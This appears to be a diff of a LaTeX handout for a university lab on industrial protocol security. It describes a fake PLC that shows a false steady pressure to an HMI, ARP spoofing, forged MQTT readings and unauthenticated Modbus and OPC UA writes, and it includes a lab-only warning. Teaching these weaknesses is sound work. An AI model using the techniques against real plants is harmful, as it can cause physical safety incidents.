+   || compressor 1 | valve 1 | refill 0 | heartbeat 0
+GST  80 bar | HPT  80 bar | stop 0 | manual 0 | operational 1 | blowout 0
+   || compressor 1 | valve 1 | refill 0 | heartbeat 0
 \end{lstlisting}
-The client cannot tell. If an HMI was pointed at this IP, it would now
-display \texttt{4242} as if it were a real pump pressure. (A real
-attacker would also take over the PLC's address, for example by ARP
-spoofing; here you point the client at the fake by hand.) Stop the fake
-server with Ctrl-C.
+The client cannot tell. If the HMI were pointed at this address, it
+would show a calm plant at 80\,bar. (A real attacker would also take
+over the PLC's address, for example by ARP spoofing; here you point
+the client at the fake by hand.) Look closely, though: the pressures
+never move and the heartbeat never blinks. Stop the fake server with
+Ctrl-C.
 \end{stepbox}
 
 \needspace{8\baselineskip}
 \section*{7 -- Cleanup}
 
 \begin{stepbox}{7.1 -- Tear down}
+Make sure the plant runs again (\texttt{stop 0} in
+\texttt{modbus\_read.py}; if not, \texttt{modbus\_inject.py run}).
+Then, on your computer in \texttt{bachelor/labs/\_stack}:
 \begin{lstlisting}[language=bash]
-exit                          # leave the student shell
-docker compose down           # keep volumes; -v also wipes them
-ls captures/                  # still in bachelor/labs/_stack
+ls captures/              # your three pcaps
+./lab down                # or leave it up for the next lab
 \end{lstlisting}
-Your three PCAPs (\texttt{lab04-mb.pcap}, \texttt{lab04-ua.pcap},
-\texttt{lab04-mq.pcap}) should sit on the host -- they are mounted from
-the container.
+{\raggedright Your three PCAPs (\texttt{lab04-mb.pcap}, \texttt{lab04-ua.pcap},
+\texttt{lab04-mq.pcap}) sit in \texttt{\_stack/captures/} on your
+computer: the terminal's \texttt{/labs/captures} is that folder.\par}
 \end{stepbox}
 
 \needspace{18\baselineskip}
@@ -508,25 +584,28 @@ Hand in:
   \item All three PCAPs (Modbus, OPC UA, MQTT).
   \item Annotated MBAP byte table (Step 2.3) -- mark every byte with its
         meaning and the IT analogue you would compare it to.
-  \item One screenshot of the OpenPLC \emph{Monitoring} page showing
-        \texttt{QX0.0 = TRUE} after Step 2.4.
-  \item The tshark excerpt that shows \texttt{SecurityPolicy\#None}
-        and the \texttt{AnonymousIdentityToken} from Step 3.3.
-  \item A wildcard-subscribe transcript from Step 4.4.
+  \item One screenshot of the HMI or the OpenPLC \emph{Monitoring}
+        page showing the stopped plant after Step 2.4, and two
+        sentences on why the HPT write of Step 2.5 did not stick.
+  \item The tshark excerpt that shows \texttt{SecurityPolicy\#None},
+        the \texttt{AnonymousIdentityToken} and
+        \texttt{BadUserAccessDenied} from Step 3.4.
+  \item A wildcard-subscribe transcript from Steps 4.1--4.2 with your
+        forged value between the real ones.
   \item The filled-in side-by-side table from Step 5.1.
   \item A one-paragraph answer: ``\emph{Which of the three protocols
         could you put on a hostile network today, with what extra
         controls, and why?}''
-  \item (Stretch) Source of your fake PLC plus a screenshot of the
-        client receiving \texttt{4242}.
+  \item (Stretch) Source of your fake PLC plus the read output from
+        Step 6.3.
 \end{itemize}
 \end{deliverbox}
 
 \begin{warnbox}
-Lab containers only. The injection, the wildcard subscribe, and the
-fake PLC all work because the lab broker, PLC, and OPC UA server were
-deliberately deployed with default insecure settings. Running any of
-these against equipment you do not own is, depending on jurisdiction,
-either a felony or a billable safety incident -- and often both.
+Lab containers only. The write, the forged reading and the fake PLC
+all work because the lab plant was deliberately deployed with insecure
+settings. Running any of these against equipment you do not own is,
+depending on jurisdiction, either a felony or a billable safety
+incident -- and often both.
 \end{warnbox}
 \end{document}
